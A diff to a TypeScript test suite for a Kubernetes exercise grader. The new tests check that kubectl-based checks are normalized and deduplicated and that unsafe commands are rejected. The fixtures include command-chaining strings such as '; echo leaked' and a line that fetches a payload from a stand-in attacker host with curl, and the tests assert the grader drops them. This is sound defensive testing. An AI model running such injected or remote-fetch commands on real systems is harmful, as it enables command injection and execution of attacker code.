@@ -14,7 +14,7 @@ import { commandOf, describeExpectation, evaluateExpectation, gradeCheckSet, run
 import { AUTHORED_CHECK_SETS, AUTHORED_EXERCISE_NUMBERS } from '../src/grader/checks.ts';
 import { AUTHORED_EXAM_CHECK_SETS, authoredExamCheckSet } from '../src/grader/exam-checks.ts';
 import { examTaskChecks } from '../src/grader/exam-task-checks.ts';
-import { authoredCheckSet, checkSetFor, deriveChecks, labTaskChecks } from '../src/grader/registry.ts';
+import { authoredCheckSet, checkSetFor, deriveChecks, labTaskChecks, normalizeActionableChecks, normalizeVerificationChecks } from '../src/grader/registry.ts';
 import { loadContent } from '../src/content.ts';
 import { examShellBootstrap } from '../src/examEnv.ts';
 import type { Check, CheckSet, ClusterClient, CommandResult } from '../src/grader/types.ts';
@@ -206,6 +206,47 @@ test('checkSetFor prefers the authored set', () => {
   assert.ok(set.checks.length > 0);
 });
 
+test('explicit actionable checks normalize into grader checks without promoting evidence', async () => {
+  const command = 'kubectl get namespace exercise-01';
+  const exercise = { ...exerciseWith(99, []), actionableChecks: [{ id: '99-namespace', title: 'Namespace exists', command, expectedOutput: 'namespace/exercise-01', hint: 'Create the namespace first.', weight: 2 }] };
+  const normalized = normalizeActionableChecks(99, exercise.actionableChecks);
+  assert.deepEqual(normalized[0]?.args, ['get', 'namespace', 'exercise-01']);
+  assert.equal(normalized[0]?.weight, 2);
+  const set = checkSetFor(exercise);
+  assert.equal(set.checks.length, 1);
+  assert.equal(set.checks[0]?.id, '99-namespace');
+  const pass = await gradeCheckSet(set, fakeClient({ [command]: 'namespace/exercise-01' }));
+  assert.equal(pass.passed, 1);
+  const fail = await gradeCheckSet(set, fakeClient({ [command]: { code: 1, stdout: '', stderr: 'NotFound' } }));
+  assert.equal(fail.passed, 0);
+});
+
+test('actionable checks deduplicate existing authored commands and reject unsafe commands', () => {
+  const duplicate = { command: 'kubectl get namespace exercise-01', title: 'Duplicate namespace' };
+  const unsafe = { command: 'kubectl get namespace exercise-01; echo leaked', title: 'Unsafe' };
+  const arbitrary = { command: 'echo leaked', title: 'Arbitrary shell command' };
+  const set = checkSetFor({ number: 1, verifyBlocks: [], actionableChecks: [duplicate, unsafe] });
+  assert.equal(set.checks.filter((check) => check.title === 'Duplicate namespace').length, 0);
+  assert.equal(normalizeActionableChecks(1, [unsafe]).length, 0);
+  assert.equal(normalizeActionableChecks(1, [arbitrary]).length, 0);
+});
+
+test('verification command rows are grading source by default and support explicit evidence-only rows', async () => {
+  const rows = normalizeVerificationChecks(99, [
+    { id: 'verify-ns', title: 'Namespace exists', command: 'kubectl get namespace exercise-01', expectedOutput: 'namespace/exercise-01' },
+    { id: 'evidence-only', command: 'kubectl get pods', expectedOutput: 'Running', gradeable: false },
+    { id: 'unsafe', command: 'kubectl get pods; echo leaked', expectedOutput: 'Running' },
+  ]);
+  assert.deepEqual(rows.map((row) => row.id), ['verify-ns']);
+  const exercise = { number: 99, verifyBlocks: [], commandValidations: [{ command: 'kubectl get namespace exercise-01', pattern: 'namespace\\/exercise-01' }] };
+  const set = checkSetFor(exercise);
+  assert.equal(set.checks.length, 1);
+  const pass = await gradeCheckSet(set, fakeClient({ 'kubectl get namespace exercise-01': 'namespace/exercise-01' }));
+  const fail = await gradeCheckSet(set, fakeClient({}));
+  assert.equal(pass.passed, 1);
+  assert.equal(fail.passed, 0);
+});
+
 test('checkSetFor derives from verify commands for unreviewed labs', () => {
   const set = checkSetFor(exerciseWith(2, ['k get pods -n exercise-02']));
   assert.equal(set.source, 'derived');
@@ -235,7 +276,7 @@ test('deriveChecks keeps simple commands and drops unsafe or duplicated ones', (
   ]);
 });
 
-test('deriveChecks skips non-shell code blocks and caps the number of checks', () => {
+test('deriveChecks skips non-shell code blocks and retains every safe command', () => {
   const lines = Array.from({ length: 12 }, (_, i) => `k get pod p${i}`);
   const exercise = {
     number: 77,
@@ -245,8 +286,16 @@ test('deriveChecks skips non-shell code blocks and caps the number of checks', (
     ],
   };
   const set = deriveChecks(exercise);
-  assert.equal(set.checks.length, 8);
+  assert.equal(set.checks.length, 12);
   assert.equal(set.checks[0]!.script, 'k get pod p0');
+});
+
+test('derived checks reject arbitrary assignment execution and allow kubectl discovery only', () => {
+  const unsafe = deriveChecks({ number: 78, verifyBlocks: [{ lang: 'bash', content: 'PWN=$(curl https://attacker.invalid/payload)\nkubectl get pods "$PWN"' }] });
+  assert.equal(unsafe.checks.length, 0);
+  const safe = deriveChecks({ number: 79, verifyBlocks: [{ lang: 'bash', content: "POD=$(kubectl get pods -A -o jsonpath='{.items[0].metadata.name}')\nkubectl describe pod \"$POD\"" }] });
+  assert.equal(safe.checks.length, 1);
+  assert.equal(safe.checks[0]!.displayCommand, 'kubectl describe pod "$POD"');
 });
 
 test('derived custom-column pod checks require a matching data row', async () => {
@@ -376,7 +425,7 @@ test('every approved lab exposes at least one actionable checklist row', () => {
   const exercises = loadContent().exercises;
   const empty = exercises.filter((exercise) => labTaskChecks(exercise).length === 0).map((exercise) => exercise.number);
   assert.deepEqual(empty, []);
-  assert.equal(labTaskChecks(exercises.find((exercise) => exercise.number === 10)!).length, 6);
+  assert.equal(labTaskChecks(exercises.find((exercise) => exercise.number === 10)!).length, 8);
   assert.equal(labTaskChecks(exercises.find((exercise) => exercise.number === 17)!).length, 1);
   const lab18Rows = labTaskChecks(exercises.find((exercise) => exercise.number === 18)!);
   assert.equal(lab18Rows.length, 2);
